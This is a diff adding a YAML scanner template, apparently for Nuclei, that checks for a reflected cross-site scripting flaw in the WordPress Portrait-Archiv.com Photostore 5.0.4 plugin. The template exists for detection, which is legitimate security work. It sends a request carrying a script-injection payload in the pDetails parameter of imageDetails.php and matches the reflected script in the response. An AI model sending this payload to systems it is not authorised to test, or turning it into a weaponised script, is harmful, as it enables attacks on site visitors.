@@ -1,0 +1,32 @@
+id: wp-portrait-archiv-xss
+info:
+  name: WordPress Portrait-Archiv.com Photostore 5.0.4 - Reflected Cross Site Scripting
+  severity: medium
+  tags:
+  - wpscan
+  - packetstorm
+  - wordpress
+  - wp-plugin
+  - wp
+  - portrait-archiv-shop
+  - xss
+  - vuln
+requests:
+- raw:
+  - 'GET /wp-content/plugins/portrait-archiv-shop/js/imageDetails.php?pDetails=);});%3C/script%3E%3Cscript%3Ealert(document.location)%3C/script%3E
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/html")
+    - contains(body, "</script><script>alert(document.location)</script>") && contains(body, "showImageDetail")
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
